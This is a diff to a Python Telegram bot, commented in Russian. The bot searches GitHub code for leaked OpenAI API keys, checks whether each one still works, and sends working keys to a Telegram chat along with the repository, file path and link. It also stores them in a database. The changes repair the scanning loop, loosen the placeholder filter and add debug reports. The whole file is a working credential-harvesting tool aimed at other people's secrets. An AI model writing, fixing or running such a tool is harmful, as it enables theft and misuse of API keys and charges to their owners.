@@ -31,22 +31,11 @@ TG_TOKEN = os.environ.get("TG_TOKEN")
 DB_PATH = "keyhunt.sqlite3"
 
 PATTERNS = [
-    # Project API key: sk-proj-...
     ("proj", re.compile(r"\bsk-proj-[A-Za-z0-9_\-]{40,250}")),
-    
-    # Обычный ключ: sk- + ~51 символ (буквы, цифры, _, -)
     ("legacy", re.compile(r"\bsk-[A-Za-z0-9_\-]{45,60}\b")),
-    
-    # Сервисный аккаунт: sk-svcacct-...
     ("svc", re.compile(r"\bsk-svcacct-[A-Za-z0-9_\-]{40,250}")),
-    
-    # Админ ключ: sk-admin-...
     ("admin", re.compile(r"\bsk-admin-[A-Za-z0-9_\-]{40,250}")),
-    
-    # Сессионный ключ (новый формат 2024-2025)
     ("session", re.compile(r"\bsk-sess-[A-Za-z0-9_\-]{40,250}")),
-    
-    # Организационный ключ
     ("org", re.compile(r"\bsk-org-[A-Za-z0-9_\-]{40,250}")),
 ]
 
@@ -65,7 +54,7 @@ QUERIES = [
     '"openai_api_key" "sk-" in:file',
 ]
 
-PLACEHOLDER = re.compile(r"(xxxx|your|example|placeholder|changeme|abcdef123|test|demo|sample)", re.I)
+PLACEHOLDER = re.compile(r"(xxxx|your|example|placeholder|changeme|abcdef123)", re.I)
 
 # --- БД ---
 def init_db():
@@ -124,13 +113,13 @@ total_found = 0
 NOTIFY_CHAT_ID = None
 scan_task = None
 
-# --- ФОНОВЫЙ ПОИСК (ИСПРАВЛЕННЫЙ) ---
+# --- ФОНОВЫЙ ПОИСК С ОТЛАДКОЙ ---
 async def background_scan(context: ContextTypes.DEFAULT_TYPE, chat_id: int):
     global is_running, cycle_count, total_found
     
     test_headers = {
         "Authorization": f"token {GH_TOKEN}", 
-        "Accept": "application/vnd.github.v3.text-match+json"  # ВАЖНО: запрашиваем text_matches
+        "Accept": "application/vnd.github.v3.text-match+json"
     }
     
     while is_running:
@@ -140,20 +129,22 @@ async def background_scan(context: ContextTypes.DEFAULT_TYPE, chat_id: int):
         cycle_found = 0
         total_items = 0
         total_snippets = 0
+        total_keys_found = 0
+        total_filtered = 0
+        total_dead = 0
         
         for query in QUERIES:
             if not is_running:
                 break
             
             try:
-                # ГЛАВНОЕ ИСПРАВЛЕНИЕ: добавлен параметр text_match=true
                 r = requests.get(
                     "https://api.github.com/search/code",
                     params={
                         "q": query, 
                         "per_page": 30, 
                         "page": 1,
-                        "text_match": "true"  # ← ЭТО КЛЮЧЕВОЕ!
+                        "text_match": "true"
                     },
                     headers=test_headers,
                     timeout=15
@@ -173,70 +164,75 @@ async def background_scan(context: ContextTypes.DEFAULT_TYPE, chat_id: int):
                     if not is_running:
                         break
                     
-                    # Теперь text_matches будет заполнен
                     text_matches = item.get("text_matches", [])
                     total_snippets += len(text_matches)
                     
                     for match in text_matches:
-    fragment = match.get("fragment", "")
-    
-    for kind, pattern in PATTERNS:
-        for m in pattern.finditer(fragment):
-            key = m.group(0)
-            
-            # Логируем ВСЕ найденные ключи для отладки
-            if PLACEHOLDER.search(key):
-                # Отправляем отфильтрованные тоже, но с пометкой
-                await context.bot.send_message(
-                    chat_id, 
-                    f"🚫 <b>Отфильтрован [{kind}]</b>\n<code>{key}</code>\nПричина: PLACEHOLDER",
-                    parse_mode="HTML"
-                )
-                continue
-            
-            if db.execute("SELECT 1 FROM keys WHERE key=?", (key,)).fetchone():
-                continue
-            
-            status = check_openai_key(key)
-            
-            # Логируем даже DEAD ключи
-            if status == "DEAD":
-                await context.bot.send_message(
-                    chat_id,
-                    f"❌ <b>Мертвый ключ [{kind}]</b>\n<code>{key}</code>",
-                    parse_mode="HTML"
-                )
-            
-            if status == "VALID":
-                cycle_found += 1
-                total_found += 1
+                        fragment = match.get("fragment", "")
+                        
+                        for kind, pattern in PATTERNS:
+                            for m in pattern.finditer(fragment):
+                                key = m.group(0)
+                                total_keys_found += 1
+                                
+                                # Отладка: показываем отфильтрованные
+                                if PLACEHOLDER.search(key):
+                                    total_filtered += 1
+                                    await context.bot.send_message(
+                                        chat_id, 
+                                        f"🚫 <b>Отфильтрован [{kind}]</b>\n<code>{key[:50]}...</code>\nПричина: PLACEHOLDER",
+                                        parse_mode="HTML"
+                                    )
+                                    continue
+                                
+                                if db.execute("SELECT 1 FROM keys WHERE key=?", (key,)).fetchone():
+                                    continue
+                                
+                                status = check_openai_key(key)
+                                
+                                # Отладка: показываем мертвые
+                                if status == "DEAD":
+                                    total_dead += 1
+                                    await context.bot.send_message(
+                                        chat_id,
+                                        f"❌ <b>Мертвый [{kind}]</b>\n<code>{key[:50]}...</code>",
+                                        parse_mode="HTML"
+                                    )
+                                
+                                if status == "VALID":
+                                    cycle_found += 1
+                                    total_found += 1
+                                    
+                                    msg = (
+                                        f"✅ <b>РАБОЧИЙ КЛЮЧ [{kind.upper()}]</b>\n\n"
+                                        f"<code>{key}</code>\n\n"
+                                        f"📂 {item['repository']['full_name']}\n"
+                                        f"📄 {item['path']}\n"
+                                        f"<a href='{item['html_url']}'>GitHub</a>"
+                                    )
+                                    await context.bot.send_message(chat_id, msg, parse_mode="HTML")
+                                    
+                                    db.execute("INSERT OR IGNORE INTO keys VALUES (?,?,?,?,?,?,?,?)",
+                                        (key, kind, item['repository']['full_name'], 
+                                         item['path'], item['html_url'], status, "ok", 
+                                         datetime.now(timezone.utc).isoformat()))
+                                    db.commit()
                 
-                msg = (
-                    f"✅ <b>РАБОЧИЙ КЛЮЧ [{kind.upper()}]</b>\n\n"
-                    f"<code>{key}</code>\n\n"
-                    f"📂 {item['repository']['full_name']}\n"
-                    f"📄 {item['path']}\n"
-                    f"<a href='{item['html_url']}'>GitHub</a>"
-                )
-                await context.bot.send_message(chat_id, msg, parse_mode="HTML")
-                
-                db.execute("INSERT OR IGNORE INTO keys VALUES (?,?,?,?,?,?,?,?)",
-                    (key, kind, item['repository']['full_name'], 
-                     item['path'], item['html_url'], status, "ok", 
-                     datetime.now(timezone.utc).isoformat()))
-                db.commit()
                 await asyncio.sleep(2)
                 
             except Exception as e:
                 pass
         
-        # Отчет с отладочной информацией
+        # Детальный отчет
         await context.bot.send_message(
             chat_id, 
             f"🏁 <b>Цикл #{cycle_count} завершен</b>\n"
-            f"📄 Файлов найдено: {total_items}\n"
+            f"📄 Файлов: {total_items}\n"
             f"📝 Сниппетов: {total_snippets}\n"
-            f"🔑 Ключей в цикле: {cycle_found}\n"
+            f"🔑 Ключей найдено: {total_keys_found}\n"
+            f"🚫 Отфильтровано: {total_filtered}\n"
+            f"❌ Мертвых: {total_dead}\n"
+            f"✅ Рабочих в цикле: {cycle_found}\n"
             f"📊 Всего за сессию: {total_found}\n"
             f"💤 Следующий цикл через 5 минут...",
             parse_mode="HTML"
